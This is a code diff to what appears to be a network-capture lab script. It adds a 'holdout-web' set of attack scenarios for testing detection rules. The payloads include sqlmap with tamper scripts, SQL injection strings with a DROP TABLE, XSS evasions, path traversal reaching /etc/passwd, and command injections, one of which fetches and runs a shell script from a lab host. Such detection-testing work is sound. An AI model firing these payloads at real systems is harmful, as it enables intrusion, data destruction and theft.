@@ -24,6 +24,7 @@ import argparse
 import csv
 import json
 import os
+import shlex
 import subprocess
 import sys
 import time
@@ -91,7 +92,7 @@ class Scenario:
 
 def _get(path: str, *params: str) -> str:
     """A curl GET with URL-encoded query parameters, as a browser sends them."""
-    encoded = " ".join(f"--data-urlencode '{p}'" for p in params)
+    encoded = " ".join(f"--data-urlencode {shlex.quote(p)}" for p in params)
     return f"curl -s -o /dev/null --max-time 10 --get {encoded} {WEB}{path}"
 
 
@@ -256,7 +257,86 @@ HOLDOUT_SCENARIOS = [
     ),
 ]
 
-SCENARIO_SETS = {"standard": SCENARIOS, "holdout": HOLDOUT_SCENARIOS}
+# Web attacks with different payloads, encodings and evasions from the
+# standard set, recorded before content rules are changed and kept aside to
+# check the new patterns on attacks they weren't written against.
+HOLDOUT_WEB_SCENARIOS = [
+    Scenario(
+        name="sql_injection_tampered",
+        attck_ids="T1190",
+        command=(
+            "timeout 150 sqlmap --batch --flush-session --level 2 --risk 1 "
+            "--technique BU --tamper space2comment,between "
+            f"-u '{WEB}/search?q=soup'"
+        ),
+        description="sqlmap with tamper scripts that rewrite spaces and comparisons",
+        evasion="tamper scripts: /**/ for spaces, BETWEEN for comparisons",
+    ),
+    Scenario(
+        name="sql_injection_manual",
+        attck_ids="T1190",
+        command=" && ".join(
+            _get("/search", f"q={payload}")
+            for payload in (
+                "1' OR 'a'='a",
+                "x' UNION ALL SELECT NULL,NULL-- -",
+                "1; DROP TABLE users--",
+                "1' AND SLEEP(5)-- -",
+            )
+        ),
+        description="Hand-written SQL injection: tautology, UNION, stacked and time-based",
+    ),
+    Scenario(
+        name="xss_variants",
+        attck_ids="T1190",
+        command=" && ".join(
+            _get("/search", f"q={payload}")
+            for payload in (
+                "<ScRiPt>alert(1)</sCrIpT>",
+                "<body onload=alert(1)>",
+                "<a href=javascript:alert(1)>x</a>",
+                "%3Cscript%3Ealert(1)%3C/script%3E",
+            )
+        ),
+        description="XSS with mixed case, event handlers, javascript: links, double encoding",
+        evasion="mixed case and double URL encoding",
+    ),
+    Scenario(
+        name="directory_traversal_variants",
+        attck_ids="T1190",
+        command=" && ".join(
+            _get("/download", f"file={payload}")
+            for payload in (
+                "....//....//....//etc/passwd",
+                "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+                "..%5c..%5cwindows%5cwin.ini",
+            )
+        ),
+        description="Path traversal with doubled dots, double encoding and backslashes",
+        evasion="double URL encoding and Windows separators",
+    ),
+    Scenario(
+        name="command_injection_variants",
+        attck_ids="T1190;T1059.004",
+        command=" && ".join(
+            _get("/ping", f"host={payload}")
+            for payload in (
+                "127.0.0.1\nid",
+                "127.0.0.1;${IFS}cat${IFS}/etc/passwd",
+                "`whoami`",
+                "$(curl http://172.28.0.10/x.sh|sh)",
+            )
+        ),
+        description="Command injection with newlines, $IFS, backticks and a download-and-run",
+        evasion="$IFS instead of spaces, newline separator",
+    ),
+]
+
+SCENARIO_SETS = {
+    "standard": SCENARIOS,
+    "holdout": HOLDOUT_SCENARIOS,
+    "holdout-web": HOLDOUT_WEB_SCENARIOS,
+}
 
 
 class LabError(RuntimeError):
@@ -375,7 +455,7 @@ def run_scenario(episode_id: int, scenario: Scenario, log: list[str]) -> dict:
     }
 
 
-def record(output_dir: Path, scenarios: list[Scenario]) -> None:
+def record(output_dir: Path, scenarios: list[Scenario], scenario_set: str) -> None:
     output_dir.mkdir(parents=True, exist_ok=False)
     container_dir = f"/captures/{output_dir.relative_to(CAPTURES_DIR).as_posix()}"
 
@@ -389,7 +469,11 @@ def record(output_dir: Path, scenarios: list[Scenario]) -> None:
     )
     time.sleep(2)  # let tcpdump open the interface before traffic starts
     started = lab_time()
-    compose("exec", "-d", "benign", "bash", "/lab/scripts/benign.sh")
+    search_set = "holdout" if scenario_set.startswith("holdout") else "standard"
+    compose(
+        "exec", "-d", "-e", f"SEARCH_SET={search_set}", "benign",
+        "bash", "/lab/scripts/benign.sh",
+    )
 
     rows: list[dict] = []
     log: list[str] = []
@@ -411,6 +495,7 @@ def record(output_dir: Path, scenarios: list[Scenario]) -> None:
     (output_dir / "attack-output.txt").write_text("\n".join(log), encoding="utf-8")
     manifest = {
         "recorded_at": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+        "scenario_set": scenario_set,
         "lab_clock_start": started,
         "lab_clock_end": finished,
         "hosts": HOSTS,
@@ -470,7 +555,7 @@ def main(argv: Optional[list[str]] = None) -> int:
         return 2
 
     try:
-        record(output_dir, scenarios)
+        record(output_dir, scenarios, args.scenario_set)
     except (LabError, subprocess.TimeoutExpired) as e:
         print(f"error: {e}", file=sys.stderr)
         return 1
